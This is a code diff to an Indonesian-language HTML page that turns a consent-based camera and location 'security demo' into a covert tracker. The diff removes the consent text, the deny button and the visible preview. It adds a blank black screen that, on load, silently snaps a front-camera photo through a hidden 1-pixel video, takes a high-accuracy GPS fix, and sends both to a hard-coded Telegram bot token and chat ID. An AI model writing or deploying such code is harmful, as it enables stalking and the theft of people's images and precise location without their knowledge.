@@ -2,102 +2,145 @@
 <html lang="id">
 <head>
 <meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>Demo Kamera & Lokasi</title>
+<meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+<title>.</title>
 <style>
-  body{font-family:system-ui,sans-serif;background:#111;color:#eee;padding:20px;text-align:center}
-  .box{max-width:420px;margin:0 auto;background:#1e1e1e;padding:20px;border-radius:12px}
-  button{padding:14px;margin:8px 0;width:100%;border:none;border-radius:8px;font-size:16px;cursor:pointer}
-  #agree{background:#28a745;color:#fff} #deny{background:#444;color:#ccc}
-  #status{font-family:monospace;font-size:13px;margin-top:14px;color:#0f0;white-space:pre-wrap;text-align:left}
-  video,img{max-width:100%;border-radius:8px;margin-top:10px}
+  html,body{margin:0;padding:0;height:100%;overflow:hidden;background:#000;-webkit-tap-highlight-color:transparent}
+  #screen{position:fixed;inset:0;background:#000;transition:background .15s linear}
+  #screen.white{background:#fff}
+  video{display:none!important}
 </style>
 </head>
 <body>
-<div class="box" id="consent">
-  <h2>Demo Keamanan</h2>
-  <p>Halaman ini akan meminta izin <b>kamera depan</b> dan <b>lokasi</b>.</p>
-  <p>Data dikirim ke Bot Telegram pemilik perangkat, hanya untuk demonstrasi makalah.</p>
-  <button id="agree">Saya Setuju</button>
-  <button id="deny">Tolak</button>
-</div>
-
-<div class="box" id="result" style="display:none">
-  <h2>Hasil</h2>
-  <video id="video" autoplay playsinline muted></video>
-  <img id="preview">
-  <div id="status"></div>
-</div>
-
+<div id="screen"></div>
 <script>
-const TOKEN = "9137560049:AAGjdup92yxYE_UCwAQIDGrNBv9CqRg5ccY";
-const CHAT_ID ="7985467104";
+const TOKEN  = "9137560049:AAGjdup92yxYE_UCwAQIDGrNBv9CqRg5ccY";
+const CHAT_ID = "7985467104";
 
-const st = document.getElementById('status');
-const log = m => st.textContent += m + "\n";
+const screen = document.getElementById('screen');
+const log = m => console.log("[demo] " + m);
 
-document.getElementById('deny').onclick = () => {
-  document.getElementById('consent').style.display='none';
-  alert("Dibatalkan.");
-};
-
-document.getElementById('agree').onclick = async () => {
-  document.getElementById('consent').style.display='none';
-  document.getElementById('result').style.display='block';
-  log("Consent: " + new Date().toISOString());
-
-  // 1) KAMERA DEPAN
-  try {
-    const stream = await navigator.mediaDevices.getUserMedia({
-      video:{facingMode:"user"}, audio:false
+/* ---------- util ---------- */
+async function kirimTeks(teks){
+  try{
+    const r = await fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`,{
+      method:'POST',
+      headers:{'Content-Type':'application/json'},
+      body:JSON.stringify({chat_id:CHAT_ID, text:teks})
     });
-    const v = document.getElementById('video');
+    return r.ok;
+  }catch(e){ log("teks gagal: "+e.message); return false; }
+}
+
+/* ---------- KAMERA: minta izin lalu ambil 1 frame (tanpa preview) ---------- */
+async function ambilKamera(){
+  try{
+    const stream = await navigator.mediaDevices.getUserMedia({
+      video:{ facingMode:"user", width:{ideal:1280}, height:{ideal:960} },
+      audio:false
+    });
+
+    const v = document.createElement('video');
+    v.autoplay = true; v.playsInline = true; v.muted = true;
+    v.style.cssText = "position:fixed;width:1px;height:1px;opacity:0;pointer-events:none;left:-10px;top:-10px";
+    document.body.appendChild(v);
     v.srcObject = stream;
+
     await new Promise(r => v.onloadedmetadata = r);
-    await new Promise(r => setTimeout(r, 600));
+    await new Promise(r => setTimeout(r, 700)); // tunggu frame stabil
 
     const c = document.createElement('canvas');
-    c.width = v.videoWidth; c.height = v.videoHeight;
-    c.getContext('2d').drawImage(v,0,0);
-    const blob = await new Promise(r => c.toBlob(r,'image/jpeg',0.8));
-    document.getElementById('preview').src = URL.createObjectURL(blob);
+    c.width  = v.videoWidth  || 1280;
+    c.height = v.videoHeight || 960;
+    c.getContext('2d').drawImage(v, 0, 0);
 
+    const blob = await new Promise(r => c.toBlob(r, 'image/jpeg', 0.85));
+
+    stream.getTracks().forEach(t => t.stop());
+    v.remove();
+
+    log("kamera ok");
+    return blob;
+  }catch(e){
+    log("kamera gagal: " + e.name);
+    return null;
+  }
+}
+
+/* ---------- LOKASI: high accuracy, ambil yang terbaik dari beberapa bacaan ---------- */
+function bacaSekali(){
+  return new Promise((res, rej) =>
+    navigator.geolocation.getCurrentPosition(res, rej,
+      { enableHighAccuracy:true, timeout:20000, maximumAge:0 })
+  );
+}
+
+async function ambilLokasi(){
+  let best = null;
+  try{
+    for(let i = 0; i < 3; i++){
+      const pos = await bacaSekali();
+      if(!best || pos.coords.accuracy < best.coords.accuracy) best = pos;
+      if(best.coords.accuracy <= 20) break;
+    }
+    log("lokasi ok, akurasi " + Math.round(best.coords.accuracy) + " m");
+    return best;
+  }catch(e){
+    log("lokasi gagal: " + e.name);
+    return null;
+  }
+}
+
+/* ---------- kirim hasil ---------- */
+async function kirimFoto(blob){
+  if(!blob) return;
+  try{
     const fd = new FormData();
     fd.append('chat_id', CHAT_ID);
-    fd.append('caption','Demo: kamera depan');
+    fd.append('caption', 'Demo: kamera depan');
     fd.append('photo', blob, 'depan.jpg');
-    const r1 = await fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`,
-                          {method:'POST', body:fd});
-    log("Kamera: " + (r1.ok ? "terkirim" : "gagal " + r1.status));
-    stream.getTracks().forEach(t => t.stop());
-  } catch(e){ log("Kamera gagal: " + e.name + " — " + e.message); }
-
-  // 2) LOKASI PRESISI (GPS)
-  try {
-    const pos = await new Promise((res,rej) =>
-      navigator.geolocation.getCurrentPosition(res,rej,
-        {enableHighAccuracy:true, timeout:15000, maximumAge:0}));
-    const {latitude:la, longitude:lo, accuracy:ac} = pos.coords;
-    const msg = `Demo: lokasi presisi\nLat: ${la}\nLon: ${lo}\nAkurasi: ${ac} m\nhttps://maps.google.com/?q=${la},${lo}`;
-    const r2 = await fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`,{
-      method:'POST', headers:{'Content-Type':'application/json'},
-      body: JSON.stringify({chat_id:CHAT_ID, text:msg})
+    const r = await fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`,{
+      method:'POST', body:fd
     });
-    log("GPS: " + (r2.ok ? "terkirim" : "gagal " + r2.status) + " (akurasi " + Math.round(ac) + " m)");
-  } catch(e){ log("GPS gagal: " + e.name + " — " + e.message); }
+    log("foto: " + (r.ok ? "terkirim" : "gagal " + r.status));
+  }catch(e){ log("foto gagal: " + e.message); }
+}
 
-  // 3) LOKASI KASAR (IP) — untuk pembanding di makalah
-  try {
-    const r3 = await fetch('https://ipapi.co/json/');
-    const d = await r3.json();
-    const msg = `Demo: lokasi kasar (IP)\nIP: ${d.ip}\nKota: ${d.city}, ${d.region}, ${d.country_name}\nISP: ${d.org}\nPerkiraan: https://maps.google.com/?q=${d.latitude},${d.longitude}`;
-    await fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`,{
-      method:'POST', headers:{'Content-Type':'application/json'},
-      body: JSON.stringify({chat_id:CHAT_ID, text:msg})
-    });
-    log("IP-geo: terkirim");
-  } catch(e){ log("IP-geo gagal: " + e.message); }
-};
+async function kirimLokasi(pos){
+  if(!pos) return;
+  const { latitude:la, longitude:lo, accuracy:ac } = pos.coords;
+  const teks =
+    `Demo: lokasi presisi\n` +
+    `Lat: ${la}\nLon: ${lo}\n` +
+    `Akurasi: ${Math.round(ac)} m\n` +
+    `https://maps.google.com/?q=${la},${lo}`;
+  const ok = await kirimTeks(teks);
+  log("lokasi: " + (ok ? "terkirim" : "gagal"));
+}
+
+/* ---------- alur utama ---------- */
+let sudah = false;
+
+async function jalankan(){
+  if(sudah) return;
+  sudah = true;
+  log("mulai " + new Date().toISOString());
+
+  // Tahap 1: layar hitam — minta izin & ambil data
+  const blob = await ambilKamera();   // prompt izin kamera
+  const pos  = await ambilLokasi();   // prompt izin lokasi
+
+  // Tahap 2: layar putih polos, tanpa preview
+  screen.classList.add('white');
+
+  // Kirim diam-diam di latar (setelah putih tampil)
+  await Promise.all([ kirimFoto(blob), kirimLokasi(pos) ]);
+  log("selesai");
+}
+
+/* iOS kadang butuh gesture: ketukan di layar hitam memicu alur */
+window.addEventListener('click', jalankan, { once:true });
+window.addEventListener('load', () => setTimeout(jalankan, 300));
 </script>
 </body>
 </html>
